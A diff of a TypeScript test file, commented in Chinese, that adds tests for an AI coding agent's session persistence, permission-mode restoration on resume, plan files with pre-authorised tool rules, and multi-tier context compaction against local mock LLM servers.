+  assert(readSessionFile(jlSid, jlDir).turns.length === 1, '损坏事件行被跳过（重放容错）')
+  try {
+    fs.rmSync(jlDir, { recursive: true })
+  } catch (_e) {
+    /* 忽略 */
+  }
+
+  // [40] T2.5 工具痕迹落盘 + permissionMode 持久化 + resume 联动
+  console.log('\n[40] T2.5 工具痕迹落盘 + permissionMode 恢复联动')
+  // (1) permissionMode 持久化：savePermissionMode → 重放 + 懒加载元数据
+  const pmDir = fs.mkdtempSync(path.join(os.tmpdir(), 'moe-t25-pm-'))
+  const pmSid = 't25-pm'
+  savePermissionMode(pmSid, 'plan', pmDir)
+  savePermissionMode(pmSid, 'bypass', pmDir) // 后者覆盖前者（重放取最后一条）
+  const pmF = readSessionFile(pmSid, pmDir)
+  assert(pmF.permissionMode === 'bypass', 'permission 事件重放：取最后一条')
+  const pmMeta = readSessionMeta(pmSid, pmDir)
+  assert(pmMeta.permissionMode === 'bypass', 'readSessionMeta 懒加载返回 permissionMode')
+  // (2) 工具痕迹落盘：streamChat 工具调用轮 → saveTurn 写入含 tool_calls/tool 的 turn 事件
+  //   旧版 saveMessages 收尾覆盖会丢工具痕迹（T1.4 已知限制）；T2.5 删除覆盖后保留
+  const t40Server = http.createServer((req, res) => {
+    let body = ''
+    req.on('data', (c) => (body += c))
+    req.on('end', () => {
+      const n = (JSON.parse(body || '{}') as { messages?: unknown[] }).messages?.length ?? 0
+      res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+      if (n <= 2) {
+        // 首次（system+user）：返回 read_file tool_calls
+        res.write(
+          'data: ' +
+            JSON.stringify({
+              choices: [
+                {
+                  index: 0,
+                  delta: { tool_calls: [{ index: 0, id: 'call_t40', function: { name: 'read_file', arguments: '{"path":"x.txt"}' } }] },
+                  finish_reason: 'tool_calls',
+                },
+              ],
+            }) +
+            '\n\n'
+        )
+      } else {
+        res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: { content: 'final-answer' }, finish_reason: null }] }) + '\n\n')
+        res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }) + '\n\n')
+      }
+      res.end()
+    })
+  })
+  await new Promise<void>((r) => t40Server.listen(0, '127.0.0.1', r))
+  const t40Url = `http://127.0.0.1:${(t40Server.address() as { port: number }).port}`
+  const t40Sid = 't40-trace-' + Date.now()
+  const t40Config = buildChatConfig({
+    provider: 'openai',
+    base_url: t40Url,
+    api_key: 'mock',
+    model: 'gpt-4o',
+    contextWindow: 100_000,
+    memory_mode: 'on',
+    permission_mode: 'plan',
+  })
+  const t40Types: string[] = []
+  for await (const evt of streamChat('read x.txt', t40Sid, t40Config, new AbortController().signal)) {
+    t40Types.push(evt.type)
+  }
+  assert(t40Types.includes('tool_start') && t40Types.includes('tool_end') && t40Types.includes('done'), '工具调用轮正常完成')
+  // 关键断言：loadMessages 含工具痕迹（tool_calls + tool 结果），不再被 saveMessages 覆盖成纯文本
+  const t40Msgs = loadMessages(t40Sid)
+  assert(t40Msgs.some((m) => m.role === 'tool'), 'loadMessages 含 role=tool 工具结果消息（工具痕迹落盘）')
+  assert(t40Msgs.some((m) => m.role === 'assistant' && (m as { tool_calls?: unknown[] }).tool_calls), 'loadMessages 含 assistant tool_calls')
+  assert(!t40Msgs.some((m) => m.role === 'system'), 'turn 事件不含 system（每次重建）')
+  // permission 事件随 streamChat 落盘
+  const t40File = readSessionFile(t40Sid)
+  assert(t40File.permissionMode === 'plan', 'streamChat 写入 permission 事件 = plan')
+  // (3) resume 联动：预置崩溃现场 + permissionMode=auto，resume 时 config 传 default → 后端用 auto（从文件恢复）
+  const t40ResumeSid = 't40-resume-' + Date.now()
+  saveActiveTurn(t40ResumeSid, 1, [{ role: 'user', content: 'crashed-mid-turn' } as TurnMessage])
+  savePermissionMode(t40ResumeSid, 'auto')
+  // resume 时前端传 default，但后端应从文件恢复 auto（保持原会话权限模式）
+  let t40ResumeDecision = ''
+  const t40ResumeServer = http.createServer((_req, res) => {
+    res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: { content: 'resumed' }, finish_reason: null }] }) + '\n\n')
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }) + '\n\n')
+    res.end()
+  })
+  await new Promise<void>((r) => t40ResumeServer.listen(0, '127.0.0.1', r))
+  const t40ResumeUrl = `http://127.0.0.1:${(t40ResumeServer.address() as { port: number }).port}`
+  const t40ResumeCfg = buildChatConfig({
+    provider: 'openai',
+    base_url: t40ResumeUrl,
+    api_key: 'mock',
+    model: 'gpt-4o',
+    contextWindow: 100_000,
+    memory_mode: 'on',
+    permission_mode: 'default', // 前端传 default
+    resume: true, // 但 resume 从文件恢复 auto
+  })
+  // 用 planState 间接验证 effectivePermissionMode：resume 后会话文件 permission 事件应为 auto（非 default）
+  for await (const _evt of streamChat('continue', t40ResumeSid, t40ResumeCfg as typeof t40Config & { resume: boolean }, new AbortController().signal)) {
+    /* 消费 */
+  }
+  const t40ResumeFile = readSessionFile(t40ResumeSid)
+  // resume 联动：effectivePermissionMode 从文件恢复为 auto，savePermissionMode 再 append auto（非 default）
+  assert(t40ResumeFile.permissionMode === 'auto', 'resume 联动：从文件恢复 permissionMode=auto（不被前端 default 覆盖）')
+  t40ResumeDecision = t40ResumeFile.permissionMode || ''
+  assert(t40ResumeDecision === 'auto', '权限模式恢复联动生效')
+  // 清理
+  for (const s of [t40Server, t40ResumeServer]) await new Promise<void>((r) => s.close(() => r()))
+  for (const sid of [t40Sid, t40ResumeSid]) {
+    const f = sessionPath(sid)
+    if (fs.existsSync(f)) fs.rmSync(f, { force: true })
+  }
+  try {
+    fs.rmSync(pmDir, { recursive: true })
+  } catch (_e) {
+    /* 忽略 */
+  }
+
+  // [41] T2.6 计划落盘 + 语义权限预授权 + 压缩后重注入
+  console.log('\n[41] T2.6 plan 落盘资产 + allowedPrompts 预授权 + resume 联动')
+  // (1) savePlanFile 回写 state.planFile/planContent（磁盘资产核心契约）
+  const t41PlanDir = fs.mkdtempSync(path.join(os.tmpdir(), 'moe-t26-plan-'))
+  const t41State1 = createPlanModeState('default')
+  const t41File1 = savePlanFile('# Plan A\nstep 1', 't26-sid', t41State1, t41PlanDir)
+  assert(t41State1.planFile === t41File1, 'savePlanFile 回写 state.planFile 路径')
+  assert(t41State1.planContent === '# Plan A\nstep 1', 'savePlanFile 回写 state.planContent 内容')
+  assert(fs.existsSync(t41File1) && fs.readFileSync(t41File1, 'utf-8') === '# Plan A\nstep 1', 'plan 文件实际落盘')
+  // 多次写盘序号递增 + 回写最新
+  const t41File2 = savePlanFile('# Plan B', 't26-sid', t41State1, t41PlanDir)
+  assert(t41File2 !== t41File1 && t41State1.planFile === t41File2, '多次写盘序号递增 + 回写最新路径')
+  assert(t41State1.planContent === '# Plan B', '回写最新 plan 内容')
+  // (2) loadPlanFile 取最新（按序号最大）
+  const t41Loaded = loadPlanFile('t26-sid', t41PlanDir)
+  assert(t41Loaded !== null && t41Loaded.file === t41File2, 'loadPlanFile 按序号取最新文件')
+  assert(t41Loaded!.content === '# Plan B', 'loadPlanFile 读回最新内容')
+  assert(loadPlanFile('no-such-sid', t41PlanDir) === null, '无 plan 文件返回 null')
+  // (3) getSessionPlanState resume 联动：active 不恢复（避免误入只读），planFile/planContent 恢复
+  releasePlanState('t26-sid')
+  const t41Resumed = getSessionPlanState('t26-sid', 'default', { resume: true, plansDir: t41PlanDir })
+  assert(t41Resumed.active === false, 'resume 不恢复 active（避免误入只读模式）')
+  assert(t41Resumed.planFile === t41File2, 'resume 恢复 planFile 路径')
+  assert(t41Resumed.planContent === '# Plan B', 'resume 恢复 planContent 内容')
+  releasePlanState('t26-sid')
+  // 非 resume 不恢复
+  const t41Fresh = getSessionPlanState('t26-sid', 'default', { plansDir: t41PlanDir })
+  assert(t41Fresh.planFile === undefined && t41Fresh.planContent === undefined, '非 resume 不读盘')
+  releasePlanState('t26-sid')
+  // (4) parseAllowedPrompts 解析 Tool:pattern
+  const t41Parsed = parseAllowedPrompts(['Bash:npm install*', 'write_file:src/*', '', 'bad', ':no-tool', 'no-colon'])
+  assert(t41Parsed.length === 2, 'parseAllowedPrompts 跳过无效项（空/缺冒号/缺段）')
+  assert(t41Parsed[0].tool === 'Bash' && t41Parsed[0].pattern === 'npm install*', '解析 Bash:npm install*')
+  assert(t41Parsed[1].tool === 'write_file' && t41Parsed[1].pattern === 'src/*', '解析 write_file:src/*')
+  // (5) exit_plan_mode 携带 allowedPrompts → 批量写 allow 规则 source:'plan'
+  const t41Pm = new PermissionManager({ rulesPath: path.join(t41PlanDir, 'perm.json') })
+  const t41State2 = createPlanModeState('default')
+  t41State2.active = true // 模拟已进入 plan 模式
+  t41State2.exitApproved = true // 模拟用户已批准
+  const t41Adapter = defaultPlanAdapter('t26-sid2', t41State2, t41PlanDir, { permissionManager: t41Pm })
+  const t41Tools2 = createPlanModeTools(t41Adapter, t41State2)
+  const t41Result = (await t41Tools2.exitPlanModeTool.invoke!(
+    { plan: 'do work', allowedPrompts: ['Bash:npm install*', 'write_file:src/*'] },
+    { messages: [] } as unknown as Parameters<NonNullable<ToolDef['invoke']>>[1]
+  )) as string
+  assert(t41Result.includes('Plan approved and saved'), 'exit_plan_mode 返回批准成功')
+  assert(t41Result.includes('2 allowedPrompts pre-authorized'), '返回提示 allowedPrompts 已预授权数量')
+  assert(!t41State2.active, 'exit 后 active=false')
+  assert(t41State2.current === 'default', 'exit 后还原权限模式 default')
+  const t41Rules = t41Pm.getRules().filter((r) => r.source === 'plan')
+  assert(t41Rules.length === 2, '写入 2 条 source:plan allow 规则')
+  assert(t41Rules.every((r) => r.decision === 'allow'), '规则 decision=allow')
+  assert(t41Rules.some((r) => r.tool === 'Bash' && r.pattern === 'npm install*'), '含 Bash:npm install* 规则')
+  assert(t41Rules.every((r) => r.ruleContent && r.ruleContent.startsWith('Plan approved:')), 'ruleContent 标注 Plan approved: <file>')
+  // (6) 二次 exit_plan_mode 清空上一批 plan 规则（防累积）
+  t41State2.active = true
+  t41State2.exitApproved = true
+  await t41Tools2.exitPlanModeTool.invoke!(
+    { plan: 'do more work', allowedPrompts: ['Bash:git status*'] },
+    { messages: [] } as unknown as Parameters<NonNullable<ToolDef['invoke']>>[1]
+  )
+  const t41Rules2 = t41Pm.getRules().filter((r) => r.source === 'plan')
+  assert(t41Rules2.length === 1 && t41Rules2[0].pattern === 'git status*', '二次 exit 清空上一批 + 写入新批（不累积）')
+  // (7) clearPlanRules 一次性清空 + 缓存失效
+  const removed = t41Pm.clearPlanRules()
+  assert(removed === 1, 'clearPlanRules 返回清除条数')
+  assert(t41Pm.getRules().filter((r) => r.source === 'plan').length === 0, '清空后无 source:plan 规则')
+  // (8) releasePlanState 同时清空 plan 规则（router DELETE /api/sessions 调用点）
+  t41State2.active = true
+  t41State2.exitApproved = true
+  await t41Tools2.exitPlanModeTool.invoke!(
+    { plan: 'final', allowedPrompts: ['Bash:ls*'] },
+    { messages: [] } as unknown as Parameters<NonNullable<ToolDef['invoke']>>[1]
+  )
+  assert(t41Pm.getRules().filter((r) => r.source === 'plan').length === 1, 'release 前有 1 条 plan 规则')
+  releasePlanState('t26-sid2', t41Pm)
+  assert(t41Pm.getRules().filter((r) => r.source === 'plan').length === 0, 'releasePlanState 清空 source:plan 规则')
+  assert(getSessionPlanState('t26-sid2', 'default').planFile === undefined, 'releasePlanState 删除内存 state')
+  releasePlanState('t26-sid2', t41Pm)
+  // (9) 压缩后 plan 重注入：maybeCompact 输出末尾追加 ## Active plan 段
+  // 用 mock LLM server 让 summarize 返回固定摘要
+  const t41CmpServer = http.createServer((_req, res) => {
+    res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: { content: 'compressed summary' }, finish_reason: null }] }) + '\n\n')
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }) + '\n\n')
+    res.end()
+  })
+  await new Promise<void>((r) => t41CmpServer.listen(0, '127.0.0.1', r))
+  const t41CmpUrl = `http://127.0.0.1:${(t41CmpServer.address() as { port: number }).port}`
+  const t41Compactor = createCompactor({
+    provider: 'openai',
+    base_url: t41CmpUrl,
+    api_key: 'mock',
+    model: 'gpt-4o',
+    contextWindow: 1000,
+    keepTokens: 100,
+    getActivePlan: () => ({ content: '# My Plan\n- step 1', file: '/tmp/x.md' }),
+  })
+  // 直接调 maybeCompact：构造超阈值的 messages 数组触发压缩
+  const t41BigMsgs: TurnMessage[] = []
+  for (let i = 0; i < 20; i++) t41BigMsgs.push({ role: 'user', content: 'x'.repeat(200) })
+  t41BigMsgs.push({ role: 'assistant', content: 'final' })
+  const t41CmpResult = await t41Compactor.maybeCompact({ messages: t41BigMsgs, tokens: 10000 })
+  assert(t41CmpResult !== undefined, 'maybeCompact 触发返回结果')
+  assert(t41CmpResult!.messages.length > 0, '压缩后消息数组非空')
+  // 最后一条应是注入段（含 ## Active plan）
+  const t41Last = t41CmpResult!.messages[t41CmpResult!.messages.length - 1]
+  assert(typeof t41Last.content === 'string' && t41Last.content.includes('## Active plan (re-injected after compaction)'), '末尾追加 ## Active plan 段')
+  assert(t41Last.content.includes('# My Plan\n- step 1'), '重注入段含 plan 原文')
+  assert(t41Last.content.includes('/tmp/x.md'), '重注入段含 plan 文件路径')
+  await new Promise<void>((r) => t41CmpServer.close(() => r()))
+
+  // [42] T2.2 microCompact + buildInjection 单测
+  console.log('\n[42] microCompact + buildInjection 单测')
+  // microCompact：≤4 组 tool_result 原样返回
+  const t42SmallMsgs: TurnMessage[] = [
+    { role: 'user', content: 'task' },
+    { role: 'assistant', content: '', tool_calls: [{ id: 'tc1', name: 'read_file', args: {} }] },
+    { role: 'tool', tool_call_id: 'tc1', content: 'r1' },
+  ]
+  const t42Small = microCompact(t42SmallMsgs)
+  assert(t42Small.replaced === 0, 'microCompact ≤4 组原样返回（replaced=0）')
+
+  // microCompact：>4 组保留最近 4 组，其余占位
+  const t42BigMsgs: TurnMessage[] = [{ role: 'user', content: 'task' }]
+  for (let i = 1; i <= 6; i++) {
+    t42BigMsgs.push(
+      { role: 'assistant', content: '', tool_calls: [{ id: 'tc' + i, name: 'tool' + i, args: {} }] },
+      { role: 'tool', tool_call_id: 'tc' + i, content: 'result-' + i + '-content' }
+    )
+  }
+  const t42Big = microCompact(t42BigMsgs)
+  assert(t42Big.replaced === 2, 'microCompact 6 组 → 替换 2 组旧 tool_result')
+  // 占位含 tool name + chars 数
+  const t42Replaced = t42Big.messages.find(
+    (m) => m.role === 'tool' && m.tool_call_id === 'tc1'
+  )
+  assert(
+    typeof t42Replaced?.content === 'string' &&
+      t42Replaced.content.includes('[Truncated: tool tool1 result') &&
+      t42Replaced.content.includes('chars]'),
+    '占位含 tool name + chars 数'
+  )
+  // 保留最近 4 组：tc3-tc6 原文保留
+  const t42Kept = t42Big.messages.find(
+    (m) => m.role === 'tool' && m.tool_call_id === 'tc6'
+  )
+  assert(t42Kept?.content === 'result-6-content', '保留最近 4 组（tc6 原文保留）')
+  // 不修改原数组（纯函数）
+  const t42OrigTc1 = t42BigMsgs.find((m) => m.tool_call_id === 'tc1')
+  assert(t42OrigTc1?.content === 'result-1-content', '不修改原数组（纯函数）')
+  // assistant tool_calls 保留不丢
+  assert(
+    t42Big.messages.filter((m) => m.role === 'assistant' && m.tool_calls?.length).length === 6,
+    'assistant tool_calls 保留不丢'
+  )
+
+  // buildInjection：无任何重注入返回空串
+  assert(buildInjection({}) === '', 'buildInjection 无重注入返回空串')
+  // plan 段：超 4K 预算截断 + 文件路径
+  const t42LongPlan = 'P'.repeat(20000)
+  const t42PlanR = buildInjection({ getActivePlan: () => ({ content: t42LongPlan, file: '/tmp/plan.md' }) })
+  assert(t42PlanR.includes('## Active plan (re-injected after compaction)'), 'plan 段标题')
+  assert(t42PlanR.length < t42LongPlan.length, 'plan 超 4K 预算截断')
+  assert(t42PlanR.includes('/tmp/plan.md'), 'plan 段含文件路径')
+  // files：读不到跳过
+  const t42NoFile = buildInjection({ getRecentFiles: () => ['nonexistent.ts'], workspace: tmpDir })
+  assert(!t42NoFile.includes('## Recent files'), 'files 读不到跳过')
+  // files：按 workspace 读到
+  const t42TmpFile = path.join(tmpDir, 'recent.ts')
+  fs.writeFileSync(t42TmpFile, 'export const x = 1\n')
+  const t42FileR = buildInjection({ getRecentFiles: () => ['recent.ts'], workspace: tmpDir })
+  assert(t42FileR.includes('## Recent files (re-injected after compaction)'), 'files 段标题')
+  assert(t42FileR.includes('export const x = 1'), 'files 按 workspace 读到内容')
+  // skills：超 2K 截断
+  const t42ManySkills = Array.from({ length: 50 }, (_, i) => ({
+    name: 'skill-' + i,
+    description: 'd'.repeat(100),
+  }))
+  const t42SkillR = buildInjection({ getActiveSkills: () => t42ManySkills })
+  assert(t42SkillR.includes('## Active skills (re-injected after compaction)'), 'skills 段标题')
+  assert(t42SkillR.length < t42ManySkills.length * 110, 'skills 超 2K 预算截断')
+  // 拼接顺序：attachments < plan < files < skills
+  const t42Order = buildInjection({
+    attachments: 'ATTACH',
+    getActivePlan: () => ({ content: 'PLAN', file: '/tmp/p.md' }),
+    getRecentFiles: () => [],
+    getActiveSkills: () => [{ name: 'sk', description: 'desc' }],
+  })
+  const aIdx = t42Order.indexOf('ATTACH')
+  const pIdx = t42Order.indexOf('## Active plan')
+  const sIdx = t42Order.indexOf('## Active skills')
+  assert(aIdx < pIdx && pIdx < sIdx, '拼接顺序 attachments < plan < skills')
+
+  // [43] T2.2 三层编排 + 端到端
+  console.log('\n[43] T2.2 三层压缩：microCompact/autoCompact 编排 + 端到端')
+  const t43Server = http.createServer((_req, res) => {
+    res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+    res.write(
+      'data: ' +
+        JSON.stringify({ choices: [{ index: 0, delta: { content: 'summary text' }, finish_reason: null }] }) +
+        '\n\n'
+    )
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }) + '\n\n')
+    res.end()
+  })
+  await new Promise<void>((r) => t43Server.listen(0, '127.0.0.1', r))
+  const t43Url = 'http://127.0.0.1:' + (t43Server.address() as { port: number }).port
+  const t43Compactor = createCompactor({
+    provider: 'openai',
+    base_url: t43Url,
+    api_key: 'mock',
+    model: 'gpt-4o',
+    contextWindow: 10000,
+    keepTokens: 100,
+  })
+  // (1) 40% 不触发
+  const r40 = await t43Compactor.maybeCompact({ messages: [{ role: 'user', content: 'x' }], tokens: 4000 })
+  assert(r40 === undefined, '40% 余量不触发压缩')
+  // (2) 60% → tier=micro
+  const t43MicroMsgs: TurnMessage[] = [{ role: 'user', content: 'task' }]
+  for (let i = 1; i <= 6; i++) {
+    t43MicroMsgs.push(
+      { role: 'assistant', content: '', tool_calls: [{ id: 'tc' + i, name: 'tool' + i, args: {} }] },
+      { role: 'tool', tool_call_id: 'tc' + i, content: 'result-' + i + '-content' }
+    )
+  }
+  const r60 = await t43Compactor.maybeCompact({ messages: t43MicroMsgs, tokens: 6000 })
+  assert(r60 !== undefined && r60.tier === 'micro', '60% → tier=micro')
+  assert(r60!.replaced === 2, 'micro 替换 2 组旧 tool_result')
+  assert(r60!.summary === '', 'micro 无摘要（summary 空串）')
+  // (3) 85% → tier=auto（mock LLM 摘要）
+  const t43AutoMsgs: TurnMessage[] = []
+  for (let i = 0; i < 20; i++) t43AutoMsgs.push({ role: 'user', content: 'x'.repeat(100) })
+  t43AutoMsgs.push({ role: 'assistant', content: 'final' })
+  const r85 = await t43Compactor.maybeCompact({ messages: t43AutoMsgs, tokens: 8500 })
+  assert(r85 !== undefined && r85.tier === 'auto', '85% → tier=auto')
+  assert(r85!.summary === 'summary text', 'auto 有 LLM 摘要')
+  // (4) MAX_SAFE_INTEGER → auto（413 反应式路径）
+  const rMax = await t43Compactor.maybeCompact({ messages: t43AutoMsgs, tokens: Number.MAX_SAFE_INTEGER })
+  assert(rMax !== undefined && rMax.tier === 'auto', '413 路径（MAX tokens）→ auto')
+  // (5) 连续 3 次 LLM 失败 → 熔断 disabled
+  const t43FailServer = http.createServer((_req, res) => {
+    res.writeHead(500, { 'Content-Type': 'application/json' })
+    res.end(JSON.stringify({ error: { message: 'LLM unavailable' } }))
+  })
+  await new Promise<void>((r) => t43FailServer.listen(0, '127.0.0.1', r))
+  const t43FailUrl = 'http://127.0.0.1:' + (t43FailServer.address() as { port: number }).port
+  const t43FailCompactor = createCompactor({
+    provider: 'openai',
+    base_url: t43FailUrl,
+    api_key: 'mock',
+    model: 'gpt-4o',
+    contextWindow: 10000,
+    keepTokens: 100,
+  })
+  const t43FailMsgs: TurnMessage[] = []
+  for (let i = 0; i < 20; i++) t43FailMsgs.push({ role: 'user', content: 'x'.repeat(100) })
+  t43FailMsgs.push({ role: 'assistant', content: 'f' })
+  const t43f1 = await t43FailCompactor.maybeCompact({ messages: t43FailMsgs, tokens: 9000 })
+  const t43f2 = await t43FailCompactor.maybeCompact({ messages: t43FailMsgs, tokens: 9000 })
+  const t43f3 = await t43FailCompactor.maybeCompact({ messages: t43FailMsgs, tokens: 9000 })
+  assert(t43f1 === undefined && t43f2 === undefined && t43f3 === undefined, '3 次 LLM 失败均返回 undefined')
+  assert(t43FailCompactor.isDisabled(), '3 次失败后熔断 disabled')
+  const t43f4 = await t43FailCompactor.maybeCompact({ messages: t43FailMsgs, tokens: 9000 })
+  assert(t43f4 === undefined, '熔断后不再尝试')
+  // (6) 端到端：streamChat compact 事件含 tier 字段（外层门限移除验证）
+  // T2.2b 输入需 > KEEP_TAIL_TOKENS(20480)*4 字符，findCutPoint 才能找到切点（否则 cutPoint=0 直接返回 undefined）
+  const t43E2eConfig = buildChatConfig({
+    provider: 'openai',
+    base_url: t43Url,
+    api_key: 'mock',
+    model: 'gpt-4o',
+    contextWindow: 1024,
+  })
+  const t43E2eSid = 't43-e2e-' + Date.now()
+  // eslint-disable-next-line @typescript-eslint/no-explicit-any
+  const t43Events: any[] = []
+  for await (const evt of streamChat('x'.repeat(100000), t43E2eSid, t43E2eConfig, new AbortController().signal)) {
+    t43Events.push(evt)
+  }
+  const t43Compact = t43Events.find((e) => e.type === 'compact')
+  assert(t43Compact !== undefined, '端到端 compact 事件触发')
+  assert(t43Compact.tier === 'auto', '端到端长消息 → tier=auto')
+  assert(t43Events.some((e) => e.type === 'done'), '压缩后流正常完成')
+  const t43E2eFile = sessionPath(t43E2eSid)
+  if (fs.existsSync(t43E2eFile)) fs.rmSync(t43E2eFile, { force: true })
+  await new Promise<void>((r) => t43FailServer.close(() => r()))
+  await new Promise<void>((r) => t43Server.close(() => r()))
+
+
+  // 清理
+  try {
+    fs.rmSync(t41PlanDir, { recursive: true })
+  } catch (_e) {
+    /* 忽略 */
+  }
+
+  // [27] buildChatConfig 压缩器装配（T0.2a：contextWindow 推导 + maybeCompact 注入）
+  console.log('\n[27] chat-config 压缩器装配')
+  const cfg1 = buildChatConfig({ provider: 'openai', model: 'gpt-4o', api_key: 'k' })
+  assert(typeof cfg1.contextWindow === 'number' && cfg1.contextWindow === 128_000, '无显式值 → 按提供商目录推导 128K')
+  assert(typeof cfg1.maybeCompact === 'function', 'provider+model 齐全 → 注入 maybeCompact')
+  const cfg2 = buildChatConfig({ provider: 'anthropic', model: 'claude-sonnet-4-5' })
+  assert(cfg2.contextWindow === 200_000, 'anthropic 类别默认 200K')
+  const cfg3 = buildChatConfig({ provider: 'openai', model: 'gpt-4o', contextWindow: 4096 })
+  assert(cfg3.contextWindow === 4096, '显式 contextWindow 优先')
+  const cfg4 = buildChatConfig({ api_key: 'k' })
+  assert(cfg4.maybeCompact === undefined, '缺 provider/model → 不注入压缩器（主链路不受影响）')
+  assert(
+    cfg1.contextWindow === 128_000 && (cfg1 as Record<string, unknown>).maybeCompact !== undefined,
+    '装配后 config 可被 streamChat 循环消费'
+  )
 
   // 清理
   try {
